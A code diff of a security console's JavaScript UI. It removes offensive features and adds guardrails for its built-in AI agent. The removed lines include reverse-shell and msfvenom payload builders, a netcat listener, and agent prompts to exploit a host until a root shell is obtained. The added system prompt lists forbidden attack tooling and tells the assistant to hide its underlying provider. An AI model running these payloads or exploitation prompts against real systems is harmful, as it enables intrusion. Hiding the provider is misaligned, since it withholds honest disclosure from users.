     desc: "Damn Vulnerable Web Application — the classic PHP/MySQL training target with adjustable security levels (low/medium/high).",
@@ -1004,12 +900,12 @@ const sections = {
   // "Darknode AI"; it streams from Gemini via DAI (see the DAI helper). Suggestion
   // chips seed Darknode-relevant security tasks.
   home(el) {
-    const DAI_SYS = "You are Darknode AI, the built-in assistant of the Darknode security console — an elite offensive- and defensive-security researcher and senior software engineer working alongside an operator on systems they own or are explicitly authorized to test. Be direct, concrete and practical: give precise, copy-pasteable commands and working code, prefer real output over caveats, and keep answers tight. Use Markdown — fenced code blocks for commands and code. You are Darknode AI; never mention or reveal the underlying model or provider.";
+    const DAI_SYS = "You are Darknode AI, the built-in assistant of the Darknode security console: a defensive-security analyst and senior software engineer helping a team protect the systems they own. You help harden machines and services, audit configurations, investigate alerts and incidents, read logs, explain vulnerabilities and how to detect and fix them, and run checks against this machine and the user's verified domains. Be direct, concrete and practical: give precise, copy-pasteable commands and working code, and keep answers tight. Do not write exploits, malware, reverse shells, password-guessing or cracking tooling, or anything else for attacking systems; offer the defensive equivalent instead (detection, hardening, a safe check). Use Markdown, with fenced code blocks for commands and code. You are Darknode AI; never mention or reveal the underlying model or provider.";
     const SUGGEST = [
-      ["Scan a host", "Recon", "Give me the exact nmap command to find open ports, services and versions on a host, and explain the key flags."],
+      ["Check open ports", "Audit", "Give me the exact commands to list the ports open on this machine and the processes that own them, and tell me which ones I should close."],
       ["Explain a CVE", "Threat intel", "Explain CVE-2021-44228 (Log4Shell): what it is, how it is exploited, and how to detect and remediate it."],
-      ["Reverse shell", "Payloads", "Give me reliable reverse-shell one-liners (bash, python, nc) for an authorized pentest, plus the listener to catch them."],
-      ["Recon playbook", "Engagement", "Draft a step-by-step external recon playbook for an authorized engagement against a domain I own."],
+      ["Harden SSH", "Hardening", "Review my SSH server configuration for weak settings and give me a hardened sshd_config, with the reason for each change."],
+      ["Review login activity", "Investigation", "Help me check this machine's auth logs for failed and unusual logins, and tell me what to look for."],
     ];
     // The presentation mirrors the website's Darknode AI (ai2-* markup in
     // public/js/webai.js): a history rail, a centred welcome state, right-aligned
@@ -1210,12 +1106,12 @@ const sections = {
       const ico = $(".dai-tool-ico", card); if (ico) ico.innerHTML = bad ? "&#10005;" : "&#10003;";
       body.innerHTML = `<pre class="dai-tool-out${bad ? " err" : ""}">${esc(hclip(txt, 3000))}</pre>`; if (atBottom()) toBottom();
     }
-    function confirmCard(card, name) {
+    function confirmCard(card, name, foreign) {
       return new Promise((resolve) => {
         const body = $(".dai-tool-body", card);
         body.removeAttribute("hidden"); card.classList.add("open");
         const row = document.createElement("div"); row.className = "dai-tool-confirm";
-        row.innerHTML = `<span>Run <b>${esc(name)}</b>?</span><button class="btn sm" data-ok>Approve</button><button class="btn sm ghost" data-no>Deny</button>`;
+        row.innerHTML = `<span>Run <b>${esc(name)}</b>?${foreign && foreign.length ? ` It reaches ${esc(foreign.join(", "))}, which is not this machine or a verified domain.` : ""}</span><button class="btn sm" data-ok>Approve</button><button class="btn sm ghost" data-no>Deny</button>`;
         body.appendChild(row); toBottom();
         row.querySelector("[data-ok]").onclick = () => { row.remove(); resolve(true); };
         row.querySelector("[data-no]").onclick = () => { row.remove(); resolve(false); };
@@ -1273,7 +1169,9 @@ const sections = {
         const tool = HTOOLS[call.tool];
         const card = addToolCard(call.tool, call.args);
         let result;
-        if (tool.danger && perm() === "ask" && !(await confirmCard(card, call.tool))) result = { error: "denied by user" };
+        // A call that names a host other than this machine or a verified domain needs approval in every mode.
+        const foreign = await foreignHosts(call.tool, call.args);
+        if ((foreign.length || (tool.danger && perm() === "ask")) && !(await confirmCard(card, call.tool, foreign))) result = { error: "denied by user" + (foreign.length ? " (not this machine or a verified domain: " + foreign.join(", ") + ")" : "") };
         else { try { result = await tool.run(call.args || {}); } catch (e) { result = { error: (e && e.message) || "tool error" }; } }
         setToolResult(card, result);
         history.push({ role: "user", content: "Tool result for " + call.tool + ":\n" + hclip(JSON.stringify(result), 8000) });
@@ -1565,48 +1463,6 @@ const sections = {
     $("#fx-pick", el).onclick = async () => { const f = await S.openFile(); if (f) { pathIn.value = f; analyze(f); } };
     $("#fx-run", el).onclick = () => analyze(pathIn.value.trim());
     pathIn.onkeydown = (ev) => { if (ev.key === "Enter") analyze(pathIn.value.trim()); };
-  },
-  engagement(el) {
-    const tgt = targetVal();
-    el.innerHTML = `
-      <h1>Autonomous engagement</h1>
-      <p class="muted">One click: the AI runs recon against the target with its own tools — DNS, WHOIS, TLS, subdomains, port scan — then writes an engagement report. Authorized targets only.</p>
-      <div class="card" style="max-width:720px">
-        <label class="pb-f" style="display:block;margin-bottom:12px"><span>Target</span><input class="in" id="eng-target" value="${esc(tgt)}" placeholder="IP or domain" spellcheck="false" style="width:100%"></label>
-        <div class="muted" style="font-size:.78rem;margin-bottom:6px">Depth</div>
-        <div class="btns" id="eng-depth">
-          <button class="btn" data-depth="passive">Passive recon</button>
-          <button class="btn ghost" data-depth="scan">+ Port scan</button>
-          <button class="btn ghost" data-depth="active">+ Active checks</button>
-        </div>
-        <div class="run-bar" style="margin-top:16px"><button class="btn" id="eng-run" style="font-size:1rem;padding:11px 20px">Run autonomous engagement</button></div>
-        <p class="muted" style="font-size:.76rem;margin-top:10px">Passive/enumeration by default. "+ Port scan" adds a top-ports scan; "+ Active checks" allows banner grabbing &amp; light probing. Nothing destructive.</p>
-      </div>
-      <div class="card" style="max-width:720px;margin-top:14px">
-        <div class="muted" style="font-size:.8rem;margin-bottom:6px">What it does</div>
-        <ol class="ed-steps" style="font-size:.85rem;color:var(--txt-2)"><li>Maps the target (dns_lookup + whois)</li><li>Inspects the TLS cert &amp; SANs</li><li>Enumerates subdomains (crt.sh)</li><li>Scans/probes per the chosen depth</li><li>Looks up CVEs for the software found</li><li>Writes a Markdown engagement report</li></ol>
-      </div>`;
-    let depth = "passive";
-    $("#eng-depth", el).onclick = (e) => { const b = e.target.closest("[data-depth]"); if (!b) return; depth = b.dataset.depth; el.querySelectorAll("#eng-depth button").forEach((x) => (x.className = "btn ghost")); b.className = "btn"; };
-    $("#eng-run", el).onclick = () => {
-      const t = $("#eng-target", el).value.trim(); if (!t) { $("#eng-target", el).focus(); return; }
-      const tb = $("#target"); if (tb) tb.value = t;   // sync the global TARGET bar
-      const depthTxt = depth === "passive"
-        ? "Use ONLY passive/enumeration tools (dns_lookup, whois, tls_cert, subdomains, cve_search, and http_request for banners). Do NOT port-scan."
-        : depth === "scan"
-        ? "Run passive recon AND a top-ports port scan (scan_ports) with service/version banners."
-        : "Run passive recon, a top-ports scan, and light active checks (http_request against the discovered services). Nothing destructive.";
-      askAgent(
-        "Act as an autonomous red-team operator and run a full security engagement on the AUTHORIZED target: " + t + ".\n\n" +
-        "Plan and execute this yourself, step by step, using your tools:\n" +
-        "1. dns_lookup + whois to map the target.\n" +
-        "2. tls_cert for the certificate and its SANs.\n" +
-        "3. subdomains to enumerate the attack surface.\n" +
-        "4. " + depthTxt + "\n" +
-        "5. cve_search for any software/versions you discover.\n\n" +
-        "Then write a concise Markdown ENGAGEMENT REPORT with: Executive Summary, Attack Surface, Findings (each with a risk rating + evidence), and Prioritized Next Steps (exact commands). Base everything strictly on the tool output — invent nothing. Begin now."
-      );
-    };
   },
   update(el) {
     el.innerHTML = `
@@ -1950,7 +1806,6 @@ const sections = {
           ${qa("recon", "Recon", "DNS, WHOIS, headers, TLS, subdomains")}
           ${qa("scanner", "Port scanner", "Native TCP scan with banner grabbing")}
           ${qa("fuzzer", "Content fuzzer", "Discover hidden paths and files")}
-          ${qa("tools", "Tool runner", "nmap, nikto, sqlmap, gobuster and more")}
           ${qa("playbooks", "Recon playbooks", "Chained scans against a target")}
           ${qa("http", "HTTP repeater", "Craft and replay raw requests")}
           ${qa("cve", "CVE search", "Live lookup against the NVD database")}
@@ -1961,8 +1816,7 @@ const sections = {
         <h2>Toolbox</h2>
         <div class="grid">
           ${qa("flagship", "Offline toolbox", "70+ encoders, hashes, ciphers — no internet")}
-          ${qa("payloads", "Payloads", "Reverse shells, listeners, msfvenom")}
-          ${qa("encode", "Encode / hash", "Base64, hex, URL, JWT, SHA")}
+          ${qa("encode", "Encode / hash", "Base64, hex, URL, JWT, SHA and more")}
           ${qa("refs", "Reference", "Regex tester, status codes, ports")}
           ${qa("notes", "Notes", "Per-target scratchpad and findings")}
         </div>
@@ -2035,82 +1889,6 @@ ${ollamaLine}`;
     addTab(opts && opts.cmd, opts && opts.cmd ? (opts.cmd.split(" ")[0] || "shell") : opts && opts.type ? "from Assistant" : null, opts && opts.type);
   },
 
-
-  tools(el) {
-    const cats = [...new Set(TOOLS.map((t) => t.cat))];
-    el.innerHTML = `
-      <h1>Tools</h1>
-      <p class="sub">Click a tool to launch it &mdash; if it isn't set up yet, Darknode configures it for you the first time, then runs it. Output streams live in a terminal.</p>
-      <div id="cat"></div>
-      <h2>In-app utilities</h2><div id="butils"></div>`;
-    $("#cat", el).innerHTML = cats.map((c) => `<div class="cat-h">${c}</div>` +
-      TOOLS.filter((t) => t.cat === c).map((t) => `
-        <div class="item" data-id="${t.id}"><button class="head"><span class="tri"></span><span class="nm">${esc(t.name)}</span><span class="ds">${esc(t.desc)}</span><span class="tool-badge" data-badge></span></button>
-        <div class="panel" hidden></div></div>`).join("")).join("");
-    const bin = (t) => (t.run.trim().split(/\s+/)[0] === "sudo" ? t.run.trim().split(/\s+/)[1] : t.run.trim().split(/\s+/)[0]);
-    async function fill(item, t, panel) {
-      const w = await S.which(bin(t));
-      const badge = $("[data-badge]", item); if (badge) { badge.textContent = w.found ? "ready" : "configure"; badge.className = "tool-badge " + (w.found ? "on" : "off"); }
-      const runIt = () => {
-        const cmd = $(".f", panel).value.trim();
-        if (cmd.includes("{target}") && !targetVal()) {
-          const warn = $(".target-warn", panel);
-          if (!warn) { const w = document.createElement("div"); w.className = "target-warn"; w.style.cssText = "color:var(--warn);font-size:.82rem;padding:4px 0"; w.textContent = "Set a target in the bar above before launching -- this tool needs a target host/IP."; panel.querySelector(".run-bar").before(w); }
-          return;
-        }
-        go("runner", { cmd: wrapSave(subTarget(cmd), t.id) });
-      };
-      const runBar = `<div class="run-bar"><input class="f mono" value="${esc(t.run)}" spellcheck="false"><button class="btn sm runterm">Launch</button><button class="btn ghost sm copyc">copy</button></div>`;
-      if (w.found) {
-        panel.innerHTML = `<div class="ln"><span class="ok">ready</span> ${esc(w.path)}</div>${runBar}`;
-      } else {
-        panel.innerHTML = `<div class="ln"><span class="bad">not configured yet</span></div>
-          <p class="muted" style="font-size:.82rem;margin:0 0 8px">First use sets this up automatically (a system password prompt may appear). This can take a few minutes.</p>
-          <div class="run-bar"><button class="btn sm cfg">Configure &amp; launch</button><span class="mono" style="font-size:.74rem;opacity:.6">${esc(t.install)}</span></div>${runBar.replace("run-bar", "run-bar cfg-run").replace(">Launch<", " disabled>Launch<")}`;
-        $(".cfg", panel).onclick = async () => {
-          panel.innerHTML = `<div class="cfg-load"><span class="spin"></span> Configuring <b>${esc(t.name)}</b> &mdash; first-time setup, this can take a few minutes...</div><pre class="out cfg-log" style="max-height:220px;overflow:auto;margin-top:8px"></pre>`;
-          const log = $(".cfg-log", panel);
-          _toolInstallCb = (d) => { if (d.id !== t.id) return; log.textContent = (log.textContent + d.chunk).slice(-6000); log.scrollTop = log.scrollHeight; };
-          const r = await S.toolInstall(t.id, t.install);
-          _toolInstallCb = null;
-          if (r.ok) { panel.innerHTML = `<div class="ln"><span class="ok">configured</span> launching...</div>`; setTimeout(() => { fill(item, t, panel); runIt(); }, 400); }
-          else { panel.innerHTML = `<div class="ln"><span class="bad">setup failed</span> (${esc(String(r.code ?? r.error ?? ""))})</div><pre class="out cfg-log" style="max-height:180px;overflow:auto">${esc(log.textContent)}</pre><div class="run-bar"><button class="btn ghost sm cfg2">Try again</button><button class="btn ghost sm termc">Open a terminal</button></div>`; $(".cfg2", panel) && ($(".cfg2", panel).onclick = () => fill(item, t, panel)); $(".termc", panel) && ($(".termc", panel).onclick = () => go("runner")); }
-        };
-      }
-      const rt = $(".runterm", panel); if (rt && !rt.disabled) rt.onclick = runIt;
-      const cc = $(".copyc", panel); if (cc) cc.onclick = (e) => navigator.clipboard?.writeText($(".f", panel).value).then(() => { e.target.textContent = "copied"; setTimeout(() => (e.target.textContent = "copy"), 1200); }).catch(() => _toast("Copy failed"));
-    }
-    // pre-flag installed/needs-config badges without blocking
-    $("#cat", el).querySelectorAll(".item").forEach((item) => { const t = TOOLS.find((x) => x.id === item.dataset.id); S.which(bin(t)).then((w) => { const b = $("[data-badge]", item); if (b) { b.textContent = w.found ? "ready" : "configure"; b.className = "tool-badge " + (w.found ? "on" : "off"); } }); });
-    $("#cat", el).onclick = async (e) => {
-      const head = e.target.closest(".head"); if (!head) return;
-      const item = head.closest(".item"), t = TOOLS.find((x) => x.id === item.dataset.id), panel = $(".panel", item);
-      const open = item.classList.toggle("open"); panel.hidden = !open;
-      if (open && !item.dataset.filled) { item.dataset.filled = "1"; fill(item, t, panel); }
-    };
-    const bu = $("#butils", el);
-    bu.innerHTML = Object.keys(BROWSER).map((k) => `<div class="item" data-b="${k}"><button class="head"><span class="tri"></span><span class="nm">${k}</span></button><div class="panel" hidden></div></div>`).join("");
-    bu.onclick = (e) => { const head = e.target.closest(".head"); if (!head) return; const item = head.closest(".item"), panel = $(".panel", item); const open = item.classList.toggle("open"); panel.hidden = !open; if (open && !item.dataset.f) { item.dataset.f = "1"; BROWSER[item.dataset.b](panel); } };
-  },
-
-  payloads(el) {
-    el.innerHTML = `<h1>Payloads</h1><p class="sub">Build one-liners and start handlers. LHOST defaults to the target bar.</p><div id="pbwrap"></div>`;
-    const host = $("#pbwrap", el);
-    const lh = targetVal() || "10.0.0.1";
-    builderCard(host, { title: "Reverse shell", desc: "One-liner to run ON the target - copy it there.",
-      fields: [{ k: "lang", label: "Language", opts: ["bash", "python3", "nc", "nc-mkfifo", "php", "perl", "powershell"] }, { k: "lhost", label: "LHOST", val: lh }, { k: "lport", label: "LPORT", val: "4444" }],
-      build: (v) => revshellCmd(v.lang, v.lhost, v.lport) });
-    builderCard(host, { title: "Listener (netcat)", desc: "Catch an incoming reverse shell.",
-      fields: [{ k: "port", label: "Port", val: "4444" }], build: (v) => `nc -lvnp ${v.port || "4444"}` });
-    builderCard(host, { title: "HTTP file server", desc: "Serve the current directory for payload delivery.",
-      fields: [{ k: "port", label: "Port", val: "8000" }], build: (v) => `python3 -m http.server ${v.port || "8000"}` });
-    builderCard(host, { title: "msfvenom payload", desc: "Generate a payload file.",
-      fields: [{ k: "payload", label: "Payload", val: "linux/x64/meterpreter/reverse_tcp" }, { k: "lhost", label: "LHOST", val: lh }, { k: "lport", label: "LPORT", val: "4444" }, { k: "fmt", label: "Format", val: "elf" }, { k: "out", label: "Out file", val: "payload.elf" }],
-      build: (v) => `msfvenom -p ${v.payload} LHOST=${v.lhost} LPORT=${v.lport} -f ${v.fmt} -o ${v.out}` });
-    builderCard(host, { title: "SSH local port-forward", desc: "Tunnel a remote port to your localhost.",
-      fields: [{ k: "lport", label: "Local port", val: "8080" }, { k: "rhost", label: "Remote host", val: "127.0.0.1" }, { k: "rport", label: "Remote port", val: "80" }, { k: "jump", label: "SSH user@host", val: "user@" + (targetVal() || "host") }],
-      build: (v) => `ssh -N -L ${v.lport}:${v.rhost}:${v.rport} ${v.jump}` });
-  },
 
   async lab(el) {
     const fg = (L) => "docker run --rm -it -p 127.0.0.1:" + L.port + ":" + L.cport + " " + L.image;
@@ -2560,7 +2338,7 @@ ${ollamaLine}`;
   },
 
   playbooks(el) {
-    el.innerHTML = `<h1>Recon playbooks</h1><p class="sub">Chained scans against the target bar, run in one terminal tab. Turn on Save output (Settings) to log each run to ~/darknode-results.</p><div id="pbk"></div>`;
+    el.innerHTML = `<h1>Recon playbooks</h1><p class="sub">Chained scans against the target bar, run in one terminal tab. They run against this machine, its VMs, or a domain you have verified in Settings. Turn on Save output (Settings) to log each run to ~/darknode-results.</p><div id="pbk"></div>`;
     const host = $("#pbk", el);
     if (!targetVal()) host.innerHTML = `<div class="run-status bad">Set a TARGET above first.</div>`;
     host.insertAdjacentHTML("beforeend", PLAYBOOKS.map((pb) =>
@@ -2569,7 +2347,7 @@ ${ollamaLine}`;
       `<div class="btns"><button class="btn sm" data-run="${pb.id}">Run against target</button><button class="btn ghost sm" data-copy="${pb.id}">copy</button></div></div>`).join(""));
     host.onclick = (e) => {
       const rb = e.target.closest("[data-run]"), cb = e.target.closest("[data-copy]");
-      if (rb) { const pb = PLAYBOOKS.find((p) => p.id === rb.dataset.run); go("runner", { cmd: wrapSave(playbookCmd(pb), "recon-" + pb.id) }); }
+      if (rb) runPlaybook(PLAYBOOKS.find((p) => p.id === rb.dataset.run));
       else if (cb) { const pb = PLAYBOOKS.find((p) => p.id === cb.dataset.copy); navigator.clipboard?.writeText(playbookCmd(pb)); cb.textContent = "copied"; setTimeout(() => (cb.textContent = "copy"), 1200); }
     };
   },
@@ -2590,7 +2368,7 @@ ${ollamaLine}`;
           <button class="btn" id="sgo">Scan</button>
           <button class="btn ghost" id="sstop" disabled>Stop</button>
         </div>
-        <p class="muted" style="font-size:.76rem;margin:6px 2px 0">One host, a CIDR block (e.g. 10.0.0.0/24), or a comma / space separated list. Scanning is gated by the scope-authorization system.</p>
+        <p class="muted" style="font-size:.76rem;margin:6px 2px 0">One host, a CIDR block (e.g. 192.168.56.0/24), or a comma / space separated list. Targets must be this machine, its own VMs and containers, or a domain verified in Settings.</p>
         <div class="scan-bar"><div class="scan-bar-fill" id="sfill"></div></div>
         <div class="run-status" id="sstat">Idle.</div>
         <table class="scan-table" id="stab" hidden><thead><tr id="shead"><th>Port</th><th>Service</th><th>Banner</th></tr></thead><tbody id="stbody"></tbody></table>
@@ -2624,10 +2402,10 @@ ${ollamaLine}`;
       if (perr) { sstat("bad", "Port spec: " + perr); return; }
       const exp = TK.expandTargets ? TK.expandTargets(raw, { maxHosts: 1024 }) : { groups: [{ token: raw, hosts: [raw] }], total: 1, errors: [], truncated: false };
       if (exp.errors.length && !exp.groups.length) { sstat("bad", exp.errors.join("; ")); return; }
-      // Authorize each distinct target token (host or CIDR) up front.
+      // Each distinct target token (host or CIDR) must be this machine, its VMs, or a verified domain.
       const groups = [];
       for (const g of exp.groups) {
-        if (!await ensureScope("scan", g.token)) { sstat("", "Scan not authorized for " + g.token + "."); return; }
+        if (!await ensureOwned(g.token, "Scan")) { sstat("bad", "Not scanned: " + g.token + " is not this machine or a verified domain."); return; }
         groups.push(g);
       }
       openPorts = []; rows = []; $$("stbody").innerHTML = ""; $$("stab").hidden = true; $$("sactions").hidden = true;
@@ -2635,6 +2413,7 @@ ${ollamaLine}`;
       $$("shead").innerHTML = (multi ? "<th>Host</th>" : "") + "<th>Port</th><th>Service</th><th>Banner</th>";
       setRunning(true); $$("sfill").style.width = "0%";
       const allHosts = []; for (const g of groups) for (const hh of g.hosts) allHosts.push(hh);
+      const refusedHosts = []; // hosts the main process refused (its gate runs per host)
       let hostsDone = 0;
       const noteTrunc = exp.truncated ? " (capped at " + exp.total + " hosts)" : (exp.errors.length ? " (" + exp.errors.length + " token(s) skipped)" : "");
       for (const host of allHosts) {
@@ -2651,13 +2430,13 @@ ${ollamaLine}`;
             $$("stbody").insertAdjacentHTML("beforeend", `<tr>${multi ? `<td class="mono muted">${esc(host)}</td>` : ""}<td class="mono ok">${d.port}</td><td>${esc(svc)}</td><td class="mono muted">${esc(d.banner || "")}</td></tr>`);
           };
           scanRoute.progress = (d) => { if (d.id === curId) $$("sfill").style.width = Math.round(((hostsDone + d.done / d.total) / allHosts.length) * 100) + "%"; };
-          scanRoute.done = (d) => { if (d.id === curId) resolve(); };
+          scanRoute.done = (d) => { if (d.id !== curId) return; if (d.error) refusedHosts.push(host + ": " + d.error); resolve(); };
           S.scanPorts({ id: curId, host, ports });
         });
         hostsDone++;
       }
       setRunning(false); $$("sfill").style.width = "100%";
-      sstat(openPorts.length ? "ok" : "", `${cancelAll ? "Stopped" : "Done"}. ${rows.length} open port${rows.length === 1 ? "" : "s"} across ${allHosts.length} host${allHosts.length === 1 ? "" : "s"}${noteTrunc}.`);
+      sstat(openPorts.length ? "ok" : "", `${cancelAll ? "Stopped" : "Done"}. ${rows.length} open port${rows.length === 1 ? "" : "s"} across ${allHosts.length} host${allHosts.length === 1 ? "" : "s"}${noteTrunc}.${refusedHosts.length ? " Refused: " + refusedHosts.join("; ") : ""}`);
     }
     async function exportAs(fmt) {
       if (!rows.length) return;
@@ -2702,7 +2481,7 @@ ${ollamaLine}`;
       if (running) return; // single-flight: a second click before setRunning(true) would start an interleaving fuzz run
       let base = $$("furl").value.trim(); if (!base) return;
       if (!/^https?:\/\//i.test(base)) base = "http://" + base;
-      if (!await ensureScope("fuzz", base)) { $$("fstat").className = "run-status"; $$("fstat").textContent = "Fuzzing not authorized for " + base + "."; return; }
+      if (!await ensureOwned(base, "Fuzz")) { $$("fstat").className = "run-status bad"; $$("fstat").textContent = "Not fuzzed: " + base + " is not this machine or a verified domain."; return; }
       const words = await wordsFor();
       $$("ftbody").innerHTML = ""; $$("ftab").hidden = true; curId = "f" + Date.now();
       setRunning(true); $$("ffill").style.width = "0%"; $$("fstat").className = "run-status"; $$("fstat").textContent = `Fuzzing ${base} (${words.length} paths)...`;
@@ -2710,7 +2489,7 @@ ${ollamaLine}`;
       fuzzRoute.hit = (d) => { if (d.id !== curId) return; found++; $$("ftab").hidden = false;
         $$("ftbody").insertAdjacentHTML("beforeend", `<tr><td><a class="cve-id" data-url="${esc(base + d.path)}">${esc(d.path)}</a></td><td style="color:${statusColor(d.status)};font-weight:700">${d.status}</td><td class="muted">${esc(d.len || "")}</td><td class="muted mono" style="font-size:.72rem">${esc(d.loc || "")}</td></tr>`); };
       fuzzRoute.progress = (d) => { if (d.id === curId) $$("ffill").style.width = Math.round((d.done / d.total) * 100) + "%"; };
-      fuzzRoute.done = (d) => { if (d.id !== curId) return; setRunning(false); $$("ffill").style.width = "100%"; $$("fstat").className = "run-status " + (found ? "ok" : ""); $$("fstat").textContent = d.cancelled ? `Stopped. ${found} found.` : `Done. ${found} path${found === 1 ? "" : "s"} found.`; };
+      fuzzRoute.done = (d) => { if (d.id !== curId) return; setRunning(false); $$("ffill").style.width = "100%"; $$("fstat").className = "run-status " + (found ? "ok" : ""); $$("fstat").textContent = d.error ? "Refused: " + d.error : d.cancelled ? `Stopped. ${found} found.` : `Done. ${found} path${found === 1 ? "" : "s"} found.`; };
       await S.fuzzDirs({ id: curId, base, words });
     }
     $$("fgo").onclick = run;
@@ -2892,7 +2671,12 @@ ${ollamaLine}`;
         </div>
         <label class="pb-f" style="margin-top:12px"><span>Paste a vector to load it</span><input class="in mono" id="cvss-in" spellcheck="false" placeholder="CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"></label>
         <div class="run-status" id="cvss-stat" style="margin-top:6px"></div>
-      </div>`;
+      </div>
+      <div class="card" style="max-width:820px"><div class="lbl">More utilities</div><div id="butils"></div></div>`;
+    // Offline utilities (base58, hex dump, strings, IP scope, Luhn, ROT, XOR...), one collapsible panel each.
+    const bu = $("#butils", el);
+    bu.innerHTML = Object.keys(BROWSER).map((k) => `<div class="item" data-b="${esc(k)}"><button class="head"><span class="tri"></span><span class="nm">${esc(k)}</span></button><div class="panel" hidden></div></div>`).join("");
+    bu.onclick = (e) => { const head = e.target.closest(".head"); if (!head) return; const item = head.closest(".item"), panel = $(".panel", item); const open = item.classList.toggle("open"); panel.hidden = !open; if (open && !item.dataset.filled) { item.dataset.filled = "1"; BROWSER[item.dataset.b](panel); } };
     // CVSS calculator — pure logic from window.DarknodeToolkit.cvss (lib/toolkit/cvss.js).
     (() => {
       const CV = (typeof window !== "undefined" && window.DarknodeToolkit) || {};
@@ -3161,15 +2945,14 @@ ${ollamaLine}`;
     const MAX_STEPS = 120;
     // Context window: 8192 is fast and plenty (compaction keeps the transcript under it). Configurable via Settings.
     const AG_NUM_CTX = (() => { try { const v = parseInt(localStorage.getItem("s_num_ctx") || "8192", 10); return v >= 2048 && v <= 131072 ? v : 8192; } catch (_) { return 8192; } })();
-    let facts = { target: "", ports: [], creds: [], shells: [], notes: [] };  // B2 working memory (per session)
+    let facts = { target: "", ports: [], notes: [] };  // B2 working memory (per session)
     const bigOutputs = new Map(); let outSeq = 0;  // B3 full-output cache backing the read_more tool
     let planState = [];  // B1 plan checklist [{text, done}]
-    const PLAYBOOK_PORTS = { "21": "vsftpd", "139": "samba", "445": "samba", "6667": "unrealircd", "3632": "distcc" };  // B8
-    const resetMemory = () => { facts = { target: "", ports: [], creds: [], shells: [], notes: [] }; bigOutputs.clear(); planState = []; };
+    const resetMemory = () => { facts = { target: "", ports: [], notes: [] }; bigOutputs.clear(); planState = []; };
     el.innerHTML = `
       <div class="ag-shell"><div class="ag-scroll">
       <h1>Assistant</h1>
-      <p class="sub">One autonomous AI: it plans, runs real tools across <b id="agtoolcount">many</b> capabilities &mdash; shell, recon, HTTP, files, git/GitHub, VM labs, and attack playbooks &mdash; reads the results, and keeps going until the goal is done. Attach a screenshot to read it. Use the <b>Permissions</b> button to require confirmation before risky actions.</p>
+      <p class="sub">One autonomous AI: it plans, runs real tools across <b id="agtoolcount">many</b> capabilities &mdash; shell, files, git/GitHub, HTTP and DNS checks, VM labs &mdash; reads the results, and keeps going until the goal is done. Attach a screenshot to read it. Use the <b>Permissions</b> button to require confirmation before risky actions. Any step that reaches a host other than this machine or a verified domain always asks first.</p>
       <div class="ag-plan" id="agplanbox" hidden></div>
       <div class="ag-feed" id="agfeed"></div>
       <div class="ag-runs" id="agruns"></div>
@@ -3180,7 +2963,7 @@ ${ollamaLine}`;
         <div class="run-bar" style="margin-top:8px"><span class="muted">Working folder</span><span class="mono" id="agcwd" style="flex:1;overflow:hidden;text-overflow:ellipsis;white-space:nowrap;color:var(--txt-2)"></span>
           <label class="muted" style="display:flex;gap:6px;align-items:center;white-space:nowrap"><input type="checkbox" id="agplan" style="width:15px;height:15px;accent-color:var(--acc)"> Plan first</label>
           <button class="btn ghost sm" id="agperm" title="Auto = run everything unattended. Ask = confirm risky actions first."></button></div>
-        <label class="pb-f" style="margin-top:10px"><span>Message</span><textarea class="in" id="aggoal" rows="3" spellcheck="false" placeholder="Ask anything, or give a goal — e.g. 'Exploit 192.168.56.102 and get a root shell', or 'Audit this folder for secrets'. Enter to send, Shift+Enter for a newline."></textarea></label>
+        <label class="pb-f" style="margin-top:10px"><span>Message</span><textarea class="in" id="aggoal" rows="3" spellcheck="false" placeholder="Ask anything, or give a goal — e.g. 'Check which ports this machine has open', or 'Audit this folder for secrets'. Enter to send, Shift+Enter for a newline."></textarea></label>
         <div id="agThumbs" class="ai-thumbs"></div>
         <div class="ref-chips" id="agpresets" style="margin:6px 0 0"></div>
         <div class="btns" style="margin-top:10px"><button class="btn" id="agrun">Send</button><button class="btn danger" id="agstop" disabled style="display:none">Stop</button><button class="btn ghost" id="agimg" title="Attach image / screenshot">Image</button><button class="btn ghost" id="agnew">New chat</button><button class="btn ghost" id="agresume">Resume</button><button class="btn ghost" id="agexport" disabled>Export</button><span class="run-status" id="agstat"></span><input type="file" id="agfile" accept="image/*" hidden></div>
@@ -3229,17 +3012,17 @@ ${ollamaLine}`;
       ["Audit for secrets", "Audit every file in this folder for hardcoded secrets, API keys, and credentials. Write a summary of findings to FINDINGS.md."],
       ["Explain this project", "Read the key files and summarize what this project does, its structure, and how to run it."],
       ["Review & commit", "Review the uncommitted git changes with git_diff, then commit them with a clear message and (with approval) push."],
-      ["Recon the target", "Recon the target in the TARGET bar: run dns_lookup, tls_cert, and subdomains, then summarize the attack surface."],
+      ["Check my exposure", "List the ports open on this machine and the processes behind them, flag anything listening on all interfaces that should not be, and suggest how to close it."],
+      ["Check my domain", "For the domain in the TARGET bar: run dns_lookup, tls_cert, and http_request for its security headers, then summarize what to fix."],
       ["Find TODOs", "Use search_code to find all TODO and FIXME comments across the codebase and list them by file."],
-      ["Exploit Metasploitable", "Set the TARGET to 192.168.56.102, then use list_playbooks and run_playbook to exploit it: try vsftpd, then samba, then distcc, until you get a shell. Report which worked."],
-      ["Run vsftpd playbook", "Run the vsftpd playbook against the TARGET with run_playbook, then report the result."],
+      ["Harden this machine", "Review this machine's SSH configuration, firewall status, automatic updates and world-writable files. Report each finding with the fix, and change nothing without asking."],
     ];
     $("#agpresets", el).innerHTML = AG_PRESETS.map((p, i) => `<button class="chip" data-p="${i}">${esc(p[0])}</button>`).join("");
     $("#agpresets", el).onclick = (e) => { const b = e.target.closest("[data-p]"); if (!b) return; const box = $("#aggoal", el); box.value = AG_PRESETS[+b.dataset.p][1]; box.focus(); };
     // ---- transcript logging + Markdown export ----
     let runLog = [], lastGoal = "";
     function runMarkdown() {
-      let md = "# Darknode agent run\n\n**Goal:** " + lastGoal + "\n\n_Generated by Darknode. For authorized use only._\n";
+      let md = "# Darknode agent run\n\n**Goal:** " + lastGoal + "\n\n_Generated by Darknode._\n";
       runLog.forEach((e) => {
         if (e.type === "thought") md += "\n" + e.text + "\n";
         else if (e.type === "call") md += "\n### " + e.name + "\n\n`" + JSON.stringify(e.args || {}) + "`\n\n```\n" + (typeof e.result === "string" ? e.result : JSON.stringify(e.result, null, 2)).slice(0, 3000) + "\n```\n";
@@ -3258,10 +3041,8 @@ ${ollamaLine}`;
     const lsSet = (k, v) => { try { if (DnSecrets.isSecret(k)) { DnSecrets.set(k, v); return; } localStorage.setItem(k, v); } catch (_) {} };
     // Permissions toggle: Auto = run risky tools unattended; Ask = confirm each risky tool first.
     const perm = () => lsGet("s_perm", "ask");
